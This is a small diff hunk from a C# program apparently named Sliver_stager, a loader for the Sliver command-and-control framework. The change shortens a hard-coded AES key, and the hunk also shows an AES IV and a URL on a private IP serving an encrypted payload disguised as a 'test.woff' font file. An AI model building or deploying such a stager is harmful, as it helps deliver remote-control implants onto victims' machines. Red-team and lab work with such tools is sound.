@@ -156,7 +156,7 @@ namespace Sliver_stager
 {
     class Program
     {
-        private static string AESKey = "D(G+KbPeShVmYq3t6v9y$B&E)H@McQfT";
+        private static string AESKey = "D(G+KbPeShVmYq3t";
         private static string AESIV = "8y/B?E(G+KbPeShV";
         private static string url = "http://192.168.24.128:8443/test.woff";
 
